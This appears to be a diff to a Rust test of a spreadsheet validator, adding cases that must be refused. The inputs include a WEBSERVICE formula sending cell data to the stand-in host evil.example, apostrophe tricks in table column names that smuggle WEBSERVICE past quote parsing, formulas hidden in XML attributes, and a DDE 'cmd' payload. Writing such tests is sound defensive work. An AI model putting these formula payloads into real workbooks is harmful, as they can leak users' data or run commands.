@@ -537,6 +537,11 @@ fn a_workbook_that_is_more_than_numbers_is_refused() {
         "WEB<!-- x -->SERVICE(A1)",
         "<![CDATA[WEBSERVICE(A1)]]>",
         "cmd|' /c calc'!A0",
+        // An apostrophe in the name of a column is no quote.
+        r#"T1[a'#]&amp;WEBSERVICE("http://evil.example/?"&amp;A2)"#,
+        r#"T1[[#All],[a']]]&amp;WEBSERVICE(A2)"#,
+        "'open&amp;WEBSERVICE(A2)",
+        "T1[open&amp;WEBSERVICE(A2)",
     ] {
         for (name, text) in [
             (
@@ -586,6 +591,17 @@ fn a_workbook_that_is_more_than_numbers_is_refused() {
         ),
         ("xl/worksheets/sheet1.xml", "<\0x\0>\0<\0f\0>\0W\0", "UTF-8"),
         ("xl/worksheets/sheet1.xml", "<x><f y=\"", "calculates with"),
+        // Formulas in attributes.
+        (
+            "xl/worksheets/sheet1.xml",
+            r#"<x><cfvo type="formula" val="LEN(WEBSERVICE(A1))"/></x>"#,
+            "calculates with",
+        ),
+        (
+            "xl/pivotCache/pivotCacheDefinition1.xml",
+            r#"<x><cacheField name="a" formula="WEBSERVICE(A1)"></cacheField></x>"#,
+            "calculates with",
+        ),
     ] {
         check("t", &own(), BOOK, &workbook(&[(name, text)]), piece);
     }
@@ -602,7 +618,7 @@ fn a_workbook_that_is_more_than_numbers_is_refused() {
     let fine = workbook(&[
         (
             "xl/worksheets/sheet1.xml",
-            r#"<worksheet><c><f t="shared">SUM( A1:B2 )+_xlfn.IFS(A1&gt;1,"WEBSERVICE(x)")*'a|b'!A1</f></c><c><is><t>WEBSERVICE(A1)</t></is></c></worksheet>"#,
+            r#"<worksheet><c><f t="shared">SUM( A1:B2 )+_xlfn.IFS(A1&gt;1,"WEBSERVICE(x)")*'a|b'!A1+SUM(T1[it''s (x|y)])</f></c><c><is><t>WEBSERVICE(A1)</t></is></c></worksheet>"#,
         ),
         (
             "xl/sharedStrings.xml",
